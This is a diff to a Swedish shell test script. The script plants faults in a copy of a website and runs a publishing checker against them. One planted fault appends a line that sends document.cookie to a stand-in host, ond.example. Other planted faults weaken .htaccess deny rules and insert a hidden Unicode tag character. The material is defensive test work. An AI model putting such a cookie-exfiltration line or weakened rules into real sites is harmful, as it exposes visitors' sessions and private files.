@@ -8,8 +8,8 @@ rm -rf "$T"; mkdir -p "$T/kopia" "$T/forrad"
 VERKTYG="$ROT/verktyg/kontrollera_publicering.py"
 
 echo '== --katalog: oförändrad kopia av publika filer'
-git -C "$ROT" ls-files -z | grep -zvE '^(README\.md|SECURITY\.md|\.gitignore|\.gitattributes|verktyg/|\.githooks/|docs/)' \
-  | (cd "$ROT" && xargs -0 cp --parents -t "$T/kopia")
+# Listan över publika filer kommer från verktyget, så att den bara finns på ett ställe.
+python3 "$VERKTYG" --lista | (cd "$ROT" && tr '\n' '\0' | xargs -0 cp --parents -t "$T/kopia")
 python3 "$VERKTYG" --katalog "$T/kopia" 2>/dev/null || true
 
 echo '== --katalog: inplanterad fil, ändrat skript, borttagen fil'
@@ -18,9 +18,13 @@ printf '\nfetch("https://ond.example/?"+document.cookie)\n' >> "$T/kopia/js/main
 rm "$T/kopia/robots.txt"
 python3 "$VERKTYG" --katalog "$T/kopia" 2>/dev/null || true
 
-echo '== --lokalt: ren klon av HEAD'
+echo '== --lokalt: ren kopia av arbetskopian'
 git clone -q "$ROT" "$T/forrad"
+# Klonen ska spegla arbetskopian, även oincheckade ändringar. Annars provas
+# senaste incheckningen och dess version av verktyget.
+(cd "$ROT" && git ls-files -z | xargs -0 cp --parents -t "$T/forrad")
 cd "$T/forrad"
+git add -A && git -c user.name=prov -c user.email=prov@example.invalid commit -qm arbetskopian --allow-empty
 python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
 
 echo '== --lokalt: nio planterade fel'
@@ -41,3 +45,34 @@ ed('.well-known/security.txt', lambda s: re.sub(r'Expires: \S+', 'Expires: 2026-
 E
 git add -A
 python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
+
+echo '== --lokalt: planterade dubbletter och motsägelser'
+git reset -q --hard
+python3 - <<'E2'
+import re
+def ed(p, f):
+    s = open(p, encoding='utf-8').read(); t = f(s); assert t != s, p
+    open(p, 'w', encoding='utf-8').write(t)
+# Ett lager i .htaccess får en lucka som det andra inte har.
+ed('.htaccess', lambda s: s.replace('|kdbx|map|php|phps|phtml|phar)|~)$"', '|map|php|phps|phtml|phar)|~)$"', 1))
+ed('.htaccess', lambda s: s.replace('(test|docs|verktyg|__pycache__|node_modules)(/|$) - [NC,R=404,L]', '(test|verktyg|__pycache__|node_modules)(/|$) - [NC,R=404,L]', 1))
+# En färg utanför paletten och ett tema som saknar en variabel.
+ed('css/style.css', lambda s: s + '\n.ny { color: #123456; }\n')
+def utan_btn_ink(s):
+    i = s.index('.pa-papper {'); j = s.index('  --btn-ink:', i)
+    return s[:j] + s[s.index('\n', j) + 1:]
+ed('css/style.css', utan_btn_ink)
+# Panelens text ändras på ett ställe men inte på det andra.
+ed('js/situationer.js', lambda s: s.replace('minst en gång per år', 'minst två gånger per år', 1))
+ed('index.html', lambda s: s.replace('<option value="val-3">Vi vill få ordning på säkerheten</option>', '<option value="val-3">Ordning och reda</option>', 1))
+# Sidfoten på en artikel får en länk som de andra sidorna inte har.
+ed('artiklar/cyberhygien-fem-vanor.html', lambda s: s.replace('</footer>', '<a href="ny.html">Ny</a></footer>', 1))
+# Delningsmetadata saknas, canonical pekar fel.
+ed('artiklar/lagspelare-i-ett-stort-lag.html', lambda s: re.sub(r'  <meta property="og:title"[^>]*>\n', '', s, count=1))
+ed('artiklar/losenordshanterare-kom-igang.html', lambda s: s.replace('artiklar/losenordshanterare-kom-igang.html">', 'artiklar/annan.html">', 1))
+# Ett taggtecken (U+E0041), som en uppräknad lista över dolda tecken missar.
+ed('integritetspolicy.html', lambda s: s.replace('<h1', '\U000E0041<h1', 1))
+E2
+git add -A
+python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
+
